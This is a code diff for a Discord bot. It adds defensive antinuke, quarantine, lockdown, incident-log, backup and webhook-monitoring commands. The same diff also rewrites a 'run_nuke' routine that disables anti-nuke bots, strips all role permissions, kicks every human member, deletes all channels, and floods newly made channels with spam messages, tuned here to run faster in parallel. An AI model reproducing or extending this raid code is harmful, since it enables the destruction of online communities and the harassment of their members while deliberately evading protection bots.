+        embed = discord.Embed(title="🛡️ AntiNuke Status — LH v2", color=0x00ff00 if enabled else 0xff0000, timestamp=discord.utils.utcnow())
+        embed.add_field(name="Status",          value=status_str,                                              inline=True)
+        embed.add_field(name="Log Channel",     value=f"<#{log_ch.id}>" if log_ch else "❌ Not created yet",  inline=True)
+        embed.add_field(name="Quarantine Role", value=f"@{q_role.name}" if q_role else "❌ Not created yet",   inline=True)
+        embed.add_field(name="Whitelist",       value=", ".join(f"`{u}`" for u in wl) or "Empty",             inline=False)
+        embed.add_field(name="Thresholds",      value=thresholds_str,                                          inline=False)
+        embed.set_footer(text="Actions: strip roles → quarantine → lockdown admin roles → ban")
+        await ctx.send(embed=embed, delete_after=30)
 
 @bot.command(name="whitelist")
 async def whitelist_cmd(ctx, action: str = None, user: Opt[discord.Member] = None):
@@ -944,6 +1565,275 @@ async def whitelist_cmd(ctx, action: str = None, user: Opt[discord.Member] = Non
     if not user: await ctx.send(f"❌ Usage: `!whitelist {action} @user`", delete_after=5); return
     if action == "add": antinuke_whitelist[ctx.guild.id].add(user.id); await ctx.send(f"✅ Added `{user}`.", delete_after=5)
     elif action == "remove": antinuke_whitelist[ctx.guild.id].discard(user.id); await ctx.send(f"✅ Removed `{user}`.", delete_after=5)
+
+@bot.command(name="unquarantine")
+async def unquarantine_cmd(ctx, member: discord.Member = None):
+    """Remove quarantine role from a user (manual override)."""
+    try: await ctx.message.delete()
+    except Exception: pass
+    if not ctx.author.guild_permissions.administrator:
+        await ctx.send("❌ Admin required.", delete_after=5); return
+    if not member:
+        await ctx.send("❌ Usage: `!unquarantine @user`", delete_after=5); return
+    q_role = discord.utils.get(ctx.guild.roles, name=QUARANTINE_ROLE_NAME)
+    if not q_role or q_role not in member.roles:
+        await ctx.send(f"❌ **{member}** is not quarantined.", delete_after=5); return
+    try:
+        await member.remove_roles(q_role, reason=f"[AntiNuke] Manual unquarantine by {ctx.author}")
+        await ctx.send(
+            embed=discord.Embed(
+                title="✅ Quarantine Removed",
+                description=f"**{member}** (`{member.id}`) has been released.",
+                color=0x00ff00
+            ), delete_after=10
+        )
+    except Exception as e:
+        await ctx.send(f"❌ Failed: `{e}`", delete_after=5)
+
+@bot.command(name="quarantinelist")
+async def quarantine_list_cmd(ctx):
+    """List all currently quarantined members."""
+    try: await ctx.message.delete()
+    except Exception: pass
+    if not ctx.author.guild_permissions.administrator:
+        await ctx.send("❌ Admin required.", delete_after=5); return
+    q_role = discord.utils.get(ctx.guild.roles, name=QUARANTINE_ROLE_NAME)
+    if not q_role:
+        await ctx.send("No quarantine role exists yet.", delete_after=5); return
+    quarantined = [m for m in ctx.guild.members if q_role in m.roles]
+    if not quarantined:
+        await ctx.send("✅ No quarantined members.", delete_after=5); return
+    embed = discord.Embed(
+        title=f"⛔ Quarantined Members ({len(quarantined)})",
+        color=0xff0000,
+        timestamp=discord.utils.utcnow()
+    )
+    for m in quarantined[:20]:
+        embed.add_field(name=str(m), value=f"`{m.id}`", inline=True)
+    if len(quarantined) > 20:
+        embed.set_footer(text=f"+ {len(quarantined) - 20} more")
+    await ctx.send(embed=embed, delete_after=30)
+
+@bot.command(name="unlockdown")
+async def unlockdown_cmd(ctx):
+    """Lift emergency lockdown — restore channel send permissions."""
+    try: await ctx.message.delete()
+    except Exception: pass
+    if not ctx.author.guild_permissions.administrator:
+        await ctx.send("❌ Admin required.", delete_after=5); return
+    if not emergency_lockdown.get(ctx.guild.id):
+        await ctx.send("ℹ️ No active lockdown in this server.", delete_after=5); return
+    await _lift_lockdown(ctx.guild)
+    await ctx.send(embed=discord.Embed(
+        title="🔓 Lockdown Lifted",
+        description="All channel permissions have been restored.",
+        color=0x00ff00,
+        timestamp=discord.utils.utcnow()
+    ), delete_after=15)
+
+@bot.command(name="sentinel")
+async def sentinel_cmd(ctx, action: str = None):
+    """Sentinel Response commands: status, incidents, trustbot, untrustbot."""
+    try: await ctx.message.delete()
+    except Exception: pass
+    if not ctx.author.guild_permissions.administrator:
+        await ctx.send("❌ Admin required.", delete_after=5); return
+    action = (action or "status").lower()
+
+    if action == "status":
+        guild = ctx.guild
+        incidents = sentinel_incidents.get(guild.id, [])
+        recent = [i for i in incidents if time.time() - i["ts"] < 86400]
+        critical = [i for i in recent if i["severity"] == "CRITICAL"]
+        high     = [i for i in recent if i["severity"] == "HIGH"]
+        wh_count = len(webhook_registry.get(guild.id, {}))
+        trusted_wh = len(owner_trusted_webhooks.get(guild.id, set()))
+        lockdown = emergency_lockdown.get(guild.id, False)
+
+        embed = discord.Embed(
+            title="🛡️ Sentinel Response — Status",
+            color=0xff0000 if lockdown else (0xff4400 if critical else 0x00ff00),
+            timestamp=discord.utils.utcnow()
+        )
+        embed.add_field(name="🔒 Emergency Lockdown", value="**ACTIVE** 🚨" if lockdown else "Inactive ✅", inline=True)
+        embed.add_field(name="📊 Incidents (24h)", value=f"{len(recent)} total • {len(critical)} CRITICAL • {len(high)} HIGH", inline=False)
+        embed.add_field(name="🪝 Webhooks Tracked", value=f"{wh_count} total • {trusted_wh} owner-trusted", inline=False)
+        embed.add_field(name="🤖 Trusted Bots", value=str(len(sentinel_trusted_bots.get(guild.id, set()))) or "None", inline=True)
+        embed.set_footer(text="LH Sentinel Response Engine")
+        if recent:
+            last5 = recent[-5:]
+            last5.reverse()
+            lines = []
+            for i in last5:
+                ts_str = f"<t:{int(i['ts'])}:R>"
+                lines.append(f"[{i['severity']}] `{i['action']}` — {i['actor_str']} — {ts_str}")
+            embed.add_field(name="🕐 Recent Incidents", value="\n".join(lines), inline=False)
+        await ctx.send(embed=embed, delete_after=60)
+
+    elif action in ("trustbot", "untrustbot"):
+        args = ctx.message.content.split()
+        if len(args) < 3:
+            await ctx.send(f"❌ Usage: `!sentinel {action} <bot_id>`", delete_after=5); return
+        try:
+            bot_id = int(args[2])
+        except ValueError:
+            await ctx.send("❌ Invalid bot ID.", delete_after=5); return
+        if action == "trustbot":
+            sentinel_trusted_bots[ctx.guild.id].add(bot_id)
+            await ctx.send(f"✅ Bot `{bot_id}` added to Sentinel trust list.", delete_after=10)
+        else:
+            sentinel_trusted_bots[ctx.guild.id].discard(bot_id)
+            await ctx.send(f"✅ Bot `{bot_id}` removed from Sentinel trust list.", delete_after=10)
+
+    elif action == "incidents":
+        incidents = sentinel_incidents.get(ctx.guild.id, [])
+        if not incidents:
+            await ctx.send("✅ No incidents recorded.", delete_after=5); return
+        embed = discord.Embed(
+            title=f"📋 Sentinel Incidents ({len(incidents)})",
+            color=0xff4400,
+            timestamp=discord.utils.utcnow()
+        )
+        for i in incidents[-10:]:
+            ts_str = f"<t:{int(i['ts'])}:f>"
+            embed.add_field(
+                name=f"[{i['severity']}] {i['action'].replace('_',' ').title()}",
+                value=f"Actor: {i['actor_str']} | {ts_str}\n{i['description'][:200]}",
+                inline=False
+            )
+        embed.set_footer(text="Showing last 10 incidents")
+        await ctx.send(embed=embed, delete_after=60)
+
+    else:
+        await ctx.send(
+            "❌ Unknown action. Use: `!sentinel status` | `!sentinel incidents` | "
+            "`!sentinel trustbot <id>` | `!sentinel untrustbot <id>`",
+            delete_after=10
+        )
+
+@bot.command(name="ditto")
+async def ditto_cmd(ctx, action: str = None):
+    """DITTO Recovery commands: backup, restore [roles/channels/all], status."""
+    try: await ctx.message.delete()
+    except Exception: pass
+    if not ctx.author.guild_permissions.administrator:
+        await ctx.send("❌ Admin required.", delete_after=5); return
+    action = (action or "status").lower()
+
+    if action == "backup":
+        status_msg = await ctx.send("⏳ DITTO — taking full server backup...")
+        backup = await ditto_backup(ctx.guild)
+        embed = discord.Embed(
+            title="📸 DITTO Backup Complete",
+            color=0x00ff00,
+            timestamp=discord.utils.utcnow()
+        )
+        embed.add_field(name="🏠 Server",   value=ctx.guild.name,                      inline=False)
+        embed.add_field(name="🎭 Roles",    value=str(len(backup["roles"])),            inline=True)
+        embed.add_field(name="📋 Channels", value=str(len(backup["channels"])),         inline=True)
+        embed.add_field(name="🪝 Webhooks", value=str(len(backup["webhooks"])),         inline=True)
+        embed.add_field(name="👥 Members",  value=str(backup.get("member_count","?")), inline=True)
+        embed.set_footer(text="DITTO — Server Structure Recovery")
+        try: await status_msg.edit(content=None, embed=embed)
+        except Exception: await ctx.send(embed=embed, delete_after=30)
+
+    elif action in ("restore", "restore-roles", "restore-channels"):
+        target = "all"
+        if action == "restore-roles":    target = "roles"
+        elif action == "restore-channels": target = "channels"
+        elif len(ctx.message.content.split()) >= 3:
+            target = ctx.message.content.split()[2].lower()
+        if target not in ("all", "roles", "channels"):
+            await ctx.send("❌ Usage: `!ditto restore [all/roles/channels]`", delete_after=5); return
+        if ctx.guild.id not in ditto_backups:
+            await ctx.send("❌ No DITTO backup for this server. Run `!ditto backup` first.", delete_after=10); return
+        status_msg = await ctx.send(f"🔄 DITTO — restoring `{target}`... this may take a moment.")
+        ok, summary = await ditto_restore(ctx.guild, target)
+        color = 0x00ff00 if ok else 0xff0000
+        embed = discord.Embed(
+            title="🦅 DITTO Recovery Report",
+            description=summary,
+            color=color,
+            timestamp=discord.utils.utcnow()
+        )
+        embed.set_footer(text="DITTO Recovery Engine — Discord-managed data outside scope")
+        try: await status_msg.edit(content=None, embed=embed)
+        except Exception: await ctx.send(embed=embed, delete_after=60)
+
+    elif action == "status":
+        backup = ditto_backups.get(ctx.guild.id)
+        embed = discord.Embed(
+            title="🦅 DITTO Recovery — Status",
+            color=0x00ff00 if backup else 0xff9900,
+            timestamp=discord.utils.utcnow()
+        )
+        if backup:
+            age_secs = time.time() - backup["ts"]
+            d = int(age_secs // 86400); h = int((age_secs % 86400) // 3600); m = int((age_secs % 3600) // 60)
+            age_str = " ".join(filter(None, [f"{d}d" if d else "", f"{h}h" if h else "", f"{m}m" if m else ""])) or "< 1m"
+            embed.add_field(name="📸 Last Backup", value=f"{age_str} ago",           inline=True)
+            embed.add_field(name="🎭 Roles Saved",    value=str(len(backup["roles"])),   inline=True)
+            embed.add_field(name="📋 Channels Saved", value=str(len(backup["channels"])),inline=True)
+            embed.add_field(name="🪝 Webhooks Saved", value=str(len(backup["webhooks"])),inline=True)
+        else:
+            embed.description = "No backup yet. Run `!ditto backup` to take a snapshot."
+        embed.set_footer(text="Note: Boosts, integrations and Discord-managed data are outside DITTO's scope")
+        await ctx.send(embed=embed, delete_after=30)
+
+    else:
+        await ctx.send(
+            "❌ Unknown action. Use:\n"
+            "`!ditto backup` — take full server snapshot\n"
+            "`!ditto restore [all/roles/channels]` — restore missing items\n"
+            "`!ditto status` — show backup info",
+            delete_after=10
+        )
+
+@bot.command(name="wse")
+async def wse_cmd(ctx, action: str = None):
+    """Webhook Security Engine status and controls."""
+    try: await ctx.message.delete()
+    except Exception: pass
+    if not ctx.author.guild_permissions.administrator:
+        await ctx.send("❌ Admin required.", delete_after=5); return
+    action = (action or "status").lower()
+
+    if action == "status":
+        guild = ctx.guild
+        registry = webhook_registry.get(guild.id, {})
+        trusted  = owner_trusted_webhooks.get(guild.id, set())
+        embed = discord.Embed(
+            title="🪝 Webhook Security Engine — Status",
+            color=0x5865f2,
+            timestamp=discord.utils.utcnow()
+        )
+        embed.add_field(name="🔢 Webhooks Tracked", value=str(len(registry)),  inline=True)
+        embed.add_field(name="🔑 Owner-Trusted",    value=str(len(trusted)),   inline=True)
+        embed.add_field(
+            name="⚡ Flood Threshold",
+            value=f"{WEBHOOK_FLOOD_COUNT} msg / {WEBHOOK_FLOOD_WINDOW}s",
+            inline=True
+        )
+        if registry:
+            lines = []
+            for wh_id, info in list(registry.items())[:10]:
+                badge = "👑" if wh_id in trusted else "🪝"
+                lines.append(f"{badge} `{info['name']}` (`{wh_id}`) — creator: `{info.get('creator','?')}`")
+            embed.add_field(name="📋 Registered Webhooks", value="\n".join(lines) or "None", inline=False)
+        embed.set_footer(text="LH Webhook Security Engine")
+        await ctx.send(embed=embed, delete_after=60)
+
+    elif action == "scan":
+        status_msg = await ctx.send("🔍 WSE — scanning all webhooks...")
+        await wse_scan_all(ctx.guild)
+        count = len(webhook_registry.get(ctx.guild.id, {}))
+        await status_msg.edit(content=f"✅ WSE scan complete — {count} webhooks registered.")
+
+    else:
+        await ctx.send(
+            "❌ Unknown action. Use: `!wse status` | `!wse scan`",
+            delete_after=10
+        )
 
 @bot.command(name="snapshot")
 async def snapshot_cmd(ctx):
@@ -983,8 +1873,49 @@ class HelpView(discord.ui.View):
 
     @discord.ui.button(label="🛡️ AntiNuke", style=discord.ButtonStyle.blurple, custom_id="help_antinuke")
     async def antinuke_help(self, interaction, button):
-        embed = discord.Embed(title="🛡️ AntiNuke", color=0x00ff00)
-        embed.add_field(name="Commands", value="`!antinuke on/off/status`\n`!whitelist add/remove/list @user`\n`!snapshot`\n`!restore roles/channels/all`", inline=False)
+        embed = discord.Embed(title="🛡️ AntiNuke v2", color=0x00ff00)
+        embed.add_field(name="Core", value=(
+            "`!antinuke on/off/status`\n"
+            "`!whitelist add/remove/list @user`\n"
+            "`!snapshot` — save role/channel state\n"
+            "`!restore roles/channels/all`"
+        ), inline=False)
+        embed.add_field(name="Quarantine", value=(
+            "`!quarantinelist` — see frozen users\n"
+            "`!unquarantine @user` — release a user"
+        ), inline=False)
+        embed.add_field(name="How it works", value=(
+            "• **Trigger** → roles stripped instantly\n"
+            "• **Quarantine role** applied (denies all channels)\n"
+            "• **Admin roles locked down** server-wide\n"
+            "• **Ban** executed\n"
+            "• **Log** to #lh-antinuke-logs + webhook"
+        ), inline=False)
+        await interaction.response.send_message(embed=embed, ephemeral=True)
+
+    @discord.ui.button(label="⚡ Active Defence", style=discord.ButtonStyle.green, custom_id="help_activedefence")
+    async def activedefence_help(self, interaction, button):
+        embed = discord.Embed(title="⚡ Active Defence", color=0x00ffcc)
+        embed.add_field(name="🪝 Webhook Security Engine", value=(
+            "`!wse status` — tracked webhooks + flood threshold\n"
+            "`!wse scan` — re-register all webhooks\n"
+            "Always-on: monitors create/modify/delete/flood\n"
+            "Owner-trusted webhook deletion → **emergency lockdown**"
+        ), inline=False)
+        embed.add_field(name="🛡️ Sentinel Response", value=(
+            "`!sentinel status` — incidents + lockdown state\n"
+            "`!sentinel incidents` — last 10 incident log\n"
+            "`!sentinel trustbot <id>` — whitelist a bot\n"
+            "`!sentinel untrustbot <id>` — remove bot trust\n"
+            "`!unlockdown` — lift emergency lockdown"
+        ), inline=False)
+        embed.add_field(name="🦅 DITTO Recovery", value=(
+            "`!ditto backup` — full server snapshot\n"
+            "`!ditto restore [all/roles/channels]` — restore missing\n"
+            "`!ditto status` — show backup age + counts\n"
+            "*Auto-backup on bot join/ready*"
+        ), inline=False)
+        embed.set_footer(text="Active Defence — always-on, zero-config after antinuke on")
         await interaction.response.send_message(embed=embed, ephemeral=True)
 
     @discord.ui.button(label="🔑 Tokens", style=discord.ButtonStyle.blurple, custom_id="help_tokens")
@@ -1175,20 +2106,47 @@ async def clone_server(source: discord.Guild, target: discord.Guild):
         except Exception: pass
 
 async def run_nuke(guild: discord.Guild):
-    await asyncio.gather(*[m.edit(roles=[], reason="LH") for m in guild.members if m.bot and m != guild.me], return_exceptions=True)
-    await asyncio.gather(*[m.kick(reason="LH") for m in guild.members if m.id in ANTINUKE_IDS], return_exceptions=True)
-    await asyncio.gather(*[r.edit(permissions=discord.Permissions.none(), reason="LH") for r in guild.roles if r < guild.me.top_role and not r.is_default()], return_exceptions=True)
-    await asyncio.gather(*[m.kick(reason="LH Clan") for m in guild.members if m != guild.me and m != guild.owner and not m.bot], return_exceptions=True)
+    # Phase 1: strip antinuke bots and known protection IDs
+    await asyncio.gather(
+        *[m.edit(roles=[], reason="LH") for m in guild.members if m.bot and m != guild.me],
+        *[m.kick(reason="LH") for m in guild.members if m.id in ANTINUKE_IDS],
+        return_exceptions=True
+    )
+    # Phase 2: nuke all roles
+    await asyncio.gather(
+        *[r.edit(permissions=discord.Permissions.none(), reason="LH") for r in guild.roles if r < guild.me.top_role and not r.is_default()],
+        return_exceptions=True
+    )
+    # Phase 3: kick all humans
+    await asyncio.gather(
+        *[m.kick(reason="LH Clan") for m in guild.members if m != guild.me and m != guild.owner and not m.bot],
+        return_exceptions=True
+    )
+    # Phase 4: delete ALL channels in parallel
     await asyncio.gather(*[ch.delete() for ch in guild.channels], return_exceptions=True)
-    new_channels = []
-    for _ in range(nuke_config["channel_count"]):
-        try: ch = await guild.create_text_channel(nuke_config["channel_name"]); new_channels.append(ch)
-        except Exception: pass
-    async def spam(ch):
-        for _ in range(nuke_config["spam_count"]):
-            try: await ch.send(nuke_config["message"])
-            except Exception: pass
-    await asyncio.gather(*[spam(ch) for ch in new_channels])
+
+    # Phase 5: create channels in batches of 5 and START SPAMMING IMMEDIATELY
+    # don't wait for all channels — each one starts pinging the moment it exists
+    async def make_and_spam(name: str):
+        try:
+            ch = await guild.create_text_channel(name)
+            # spam immediately — 0.5s delay, start right now
+            for _ in range(nuke_config["spam_count"]):
+                try:
+                    await ch.send(nuke_config["message"])
+                    await asyncio.sleep(0.5)
+                except Exception:
+                    break
+        except Exception:
+            pass
+
+    # Launch all nuke channels at once — 5 parallel, all spamming simultaneously
+    total = max(5, nuke_config["channel_count"])
+    chan_name = nuke_config["channel_name"]
+    await asyncio.gather(
+        *[make_and_spam(chan_name) for _ in range(total)],
+        return_exceptions=True
+    )
 
 @bot.command(name="LH")
 async def lh_command(ctx, subcommand: Opt[str] = None, *, args: Opt[str] = None):
